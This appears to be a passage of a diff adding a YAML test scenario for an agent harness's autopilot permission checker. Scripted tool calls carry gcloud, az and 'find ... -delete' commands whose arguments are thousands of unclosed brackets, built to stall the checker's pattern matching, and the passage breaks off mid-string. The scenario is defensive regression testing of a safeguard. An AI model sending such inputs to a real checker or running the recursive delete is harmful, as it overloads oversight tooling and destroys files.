@@ -1,0 +1,1756 @@
+scenarios:
+  - id: al-90-words-with-many-open-brackets
+    name: "under --autopilot a word of up to 14,000 characters with many opening brackets that nothing closes gets its verdict at once, as a gcloud or az word, a find pattern and a pattern of rm, instead of keeping Zest busy for minutes"
+    steps:
+      - id: repo-0
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al90-${run.id}/proj/.git/HEAD", "ref: refs/heads/main\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: repo-1
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al90-${run.id}/proj/.git/objects/keep", ""] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: repo-2
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al90-${run.id}/proj/.git/refs/keep", ""] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-0
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al90-${run.id}/proj/a.txt", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: answer
+        do: anthropic.respond
+        as: answers
+        with:
+          route: messages
+          answers:
+            - { anthropic: { content: [{ tool_use: { name: bash, input: { command: "touch asked-1; gcloud projects '[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a' x" } } }, { tool_use: { name: bash, input: { command: "touch asked-2; find . -name '[[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:][[:a:]' -delete" } } }, { tool_use: { name: bash, input: { command: "test -z \"$(ls | grep ^asked-)\"" } } }, { tool_use: { name: bash, input: { command: "false && az group '[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[: